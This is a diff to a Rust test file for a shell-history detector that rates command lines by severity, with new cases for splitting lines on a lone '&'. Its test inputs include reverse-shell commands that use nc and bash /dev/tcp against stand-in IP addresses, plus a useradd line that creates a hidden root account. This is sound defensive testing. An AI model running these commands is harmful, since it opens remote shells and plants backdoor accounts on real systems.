@@ -343,6 +343,9 @@ fn history_judges_every_command_of_a_line() {
     assert_eq!(judge("man nc; nc -e /bin/sh 203.0.113.9 443"), Some(Severity::High));
     assert_eq!(judge("grep -r x /etc || bash -i >& /dev/tcp/203.0.113.9/4444 0>&1"), Some(Severity::High));
     assert_eq!(judge("sudo apt update && sudo useradd -ou 0 -g 0 sysd"), Some(Severity::High));
+    // a lone `&` ends a command too (0.40.68 read the line as one `apt` command)
+    assert_eq!(judge("apt update & nc -e /bin/sh 1.2.3.4 443"), Some(Severity::High));
+    assert_eq!(judge("man nc &nc -e /bin/sh 1.2.3.4 443"), Some(Severity::High));
     // clearing or switching off the history
     assert_eq!(judge("history -c"), Some(Severity::Medium));
     assert_eq!(judge("history -cw"), Some(Severity::Medium));
@@ -364,6 +367,11 @@ fn history_judges_every_command_of_a_line() {
         "set -o history",
         "cd /tmp && ./x",
         "cd /dev/shm; ./x",
+        // redirections hold an `&` and split nothing
+        "grep -r 'nc -e /bin/sh' /etc 2>&1",
+        "grep -r 'nc -e /bin/sh' /etc &>/dev/null",
+        "grep -r 'nc -e /bin/sh' /etc >&2",
+        "grep -r 'nc -e /bin/sh' /etc 2>/dev/null <&0",
     ] {
         assert_eq!(judge(ordinary), None, "{ordinary}");
     }
